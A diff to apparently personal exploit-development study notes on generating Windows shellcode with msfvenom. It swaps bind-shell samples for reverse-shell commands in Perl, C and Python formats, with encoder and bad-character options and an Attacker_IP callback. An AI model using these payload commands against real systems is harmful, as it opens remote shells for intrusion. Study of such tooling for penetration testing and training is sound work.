@@ -91,10 +91,10 @@ Use msfvenom to generate shellcode
 * See sample msfvenom
 * Can use Encoder: x86/alpha_upper to avoid invalid characters in shell code (bigger size payload, btw)
 
-Sample msfvenom
-* In Perl: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=seh LPORT=4444 -f perl `
-* In C: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=seh LPORT=4444 -f c `
-* In Python: `msfvenom -p windows/shell_reverse_tcp –e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=thread LHOST=Attacker_IP LPORT=4444  -f python`
+Sample msfvenom with Unstaged payload ( so can use nc to listen)
+* In Perl: `msfvenom -p windows/shell_reverse_tcp -e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=seh LPORT=4444 -f perl `
+* In C: `msfvenom -p windows/shell_reverse_tcp -e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=seh LPORT=4444 -f c `
+* In Python: `msfvenom -p windows/shell_reverse_tcp –e x86/shikata_ga_nai -b "\x00\x0a\x0d" **EXITFUNC=thread** LHOST=Attacker_IP LPORT=4444  -f python`
 * Use Exit Thread to avoid program crash.
 * -p –payload name
 * -e –encode format
